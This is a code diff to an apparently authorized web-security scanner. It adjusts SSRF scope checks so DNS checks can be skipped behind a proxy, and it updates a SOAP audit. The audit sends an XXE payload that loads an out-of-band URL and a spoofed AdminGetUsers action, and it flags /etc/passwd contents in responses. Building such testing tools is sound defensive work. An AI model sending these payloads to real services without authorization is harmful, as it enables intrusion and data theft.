@@ -78,45 +78,48 @@ from artex_guard import (
     allow_internal_targets as _guard_allow_internal,
     check_ssrf_url as _shared_check_ssrf_url,
     enforce_program_profile as _enforce_program_profile,
+    guarded_urlopen as _guarded_urlopen,
 )
 
 
-def _check_ssrf_url(url: str, allow_private_lab: bool = False, strict_dns: bool = False):
+def _check_ssrf_url(url: str, allow_private_lab: bool = False, strict_dns: bool = False, skip_dns: bool = False):
     if strict_dns:
         os.environ["ARTEX_STRICT_DNS"] = "1"
     eff_internal = bool(allow_private_lab or _guard_allow_internal())
-    _enforce_program_profile(url, method="GET", allowed_schemes={"http", "https", "ws", "wss"}, allow_internal=eff_internal)
-    _shared_check_ssrf_url(url, allowed_schemes={"http", "https", "ws", "wss"}, allow_internal=eff_internal)
+    _enforce_program_profile(url, method="GET", allowed_schemes={"http", "https", "ws", "wss"}, allow_internal=eff_internal, skip_dns=skip_dns)
+    _shared_check_ssrf_url(url, allowed_schemes={"http", "https", "ws", "wss"}, allow_internal=eff_internal, skip_dns=skip_dns)
 
 
 class _ScopedRedirectHandler(urllib.request.HTTPRedirectHandler):
-    def __init__(self, allow_private_lab: bool = False, strict_dns: bool = False):
+    def __init__(self, allow_private_lab: bool = False, strict_dns: bool = False, skip_dns: bool = False):
         self.allow_private_lab = allow_private_lab
         self.strict_dns = strict_dns
+        self.skip_dns = skip_dns
 
     def redirect_request(self, req, fp, code, msg, headers, newurl):
-        _check_ssrf_url(newurl, allow_private_lab=self.allow_private_lab, strict_dns=self.strict_dns)
+        _check_ssrf_url(newurl, allow_private_lab=self.allow_private_lab, strict_dns=self.strict_dns, skip_dns=self.skip_dns)
         return super().redirect_request(req, fp, code, msg, headers, newurl)
 
 
 def _http_exchange(url: str, method: str = "GET", headers: dict | None = None, body: str | None = None,
                    proxy_url: str = "", timeout: float = 10.0,
                    allow_private_lab: bool = False, strict_dns: bool = False) -> dict:
-    _check_ssrf_url(url, allow_private_lab=allow_private_lab, strict_dns=strict_dns)
     req_headers = dict(headers or {})
     data_bytes = body.encode("utf-8") if body else None
-    handlers = [_ScopedRedirectHandler(allow_private_lab=allow_private_lab, strict_dns=strict_dns)]
     used_proxy = False
+    proxy_handlers = []
     if proxy_url:
         parsed_proxy = urllib.parse.urlparse(proxy_url)
         phost = parsed_proxy.hostname or "127.0.0.1"
         pport = parsed_proxy.port or 8080
         if _probe_tcp(phost, pport, timeout=0.25):
-            handlers.append(urllib.request.ProxyHandler({
+            proxy_handlers.append(urllib.request.ProxyHandler({
                 "http": f"http://{phost}:{pport}",
                 "https": f"http://{phost}:{pport}",
             }))
             used_proxy = True
+    _check_ssrf_url(url, allow_private_lab=allow_private_lab, strict_dns=strict_dns, skip_dns=used_proxy)
+    handlers = [_ScopedRedirectHandler(allow_private_lab=allow_private_lab, strict_dns=strict_dns, skip_dns=used_proxy)] + proxy_handlers
     opener = urllib.request.build_opener(*handlers)
     req = urllib.request.Request(url, data=data_bytes, headers=req_headers, method=method.upper())
     t0 = time.monotonic()
@@ -666,7 +669,10 @@ def audit_soap(cfg: dict) -> dict:
     url = str(cfg.get("url") or cfg.get("replay_url") or "").strip()
     if not url:
         return {"error": "url is required for soap audit"}
-    _check_ssrf_url(url)
+    proxy_url = _default_proxy_url(cfg.get("proxy_url"))
+    allow_lab = bool(cfg.get("allow_private_lab", False)) or _guard_allow_internal()
+    strict_dns = bool(cfg.get("strict_dns", False))
+    _check_ssrf_url(url, allow_private_lab=allow_lab, strict_dns=strict_dns, skip_dns=bool(proxy_url))
     action = str(cfg.get("soap_action") or "GetInfo")
     operation = str(cfg.get("operation") or action.rsplit("/", 1)[-1] or "GetInfo")
     oob_url = str(cfg.get("oob_url") or "")
@@ -679,7 +685,7 @@ def audit_soap(cfg: dict) -> dict:
         ("soap_action_spoof", f'<?xml version="1.0" encoding="utf-8"?><soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/"><soapenv:Body><AdminGetUsers><id>1</id></AdminGetUsers></soapenv:Body></soapenv:Envelope>'),
     ]
     if oob_url:
-        _check_ssrf_url(oob_url)
+        _check_ssrf_url(oob_url, allow_private_lab=allow_lab, strict_dns=strict_dns, skip_dns=bool(proxy_url))
         envelopes.append(("soap_xxe_oob", f'<?xml version="1.0" encoding="utf-8"?><!DOCTYPE a [<!ENTITY % e SYSTEM "{oob_url}">%e;]><soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/"><soapenv:Body><{operation}/></soapenv:Body></soapenv:Envelope>'))
     probes = []
     findings = []
@@ -687,17 +693,25 @@ def audit_soap(cfg: dict) -> dict:
         h = dict(base_hdrs)
         if pname == "soap_action_spoof":
             h["SOAPAction"] = '"AdminGetUsers"'
-        req = urllib.request.Request(url, data=body_str.encode("utf-8"), headers=h, method="POST")
-        try:
-            with _guarded_urlopen(req, timeout=8.0) as resp:
-                btxt = resp.read(32768).decode("utf-8", errors="replace")
-                st = resp.status
-        except urllib.error.HTTPError as he:
-            st = he.code
-            btxt = he.read(16384).decode("utf-8", errors="replace")
-        except Exception as exc:
-            probes.append({"probe": pname, "error": str(exc)})
-            continue
+        if proxy_url:
+            ex = _http_exchange(url, method="POST", headers=h, body=body_str, proxy_url=proxy_url, timeout=8.0, allow_private_lab=allow_lab, strict_dns=strict_dns)
+            if ex.get("error"):
+                probes.append({"probe": pname, "error": ex["error"]})
+                continue
+            st = int(ex.get("status_code") or 0)
+            btxt = str(ex.get("body") or "")
+        else:
+            req = urllib.request.Request(url, data=body_str.encode("utf-8"), headers=h, method="POST")
+            try:
+                with _guarded_urlopen(req, timeout=8.0, allow_internal=allow_lab) as resp:
+                    btxt = resp.read(32768).decode("utf-8", errors="replace")
+                    st = resp.status
+            except urllib.error.HTTPError as he:
+                st = he.code
+                btxt = he.read(16384).decode("utf-8", errors="replace")
+            except Exception as exc:
+                probes.append({"probe": pname, "error": str(exc)})
+                continue
         probes.append({"probe": pname, "status": st, "len": len(btxt)})
         if "root:x:0:0" in btxt:
             findings.append({"type": "soap_xxe_file_disclosure", "severity": "CRITICAL", "probe": pname})
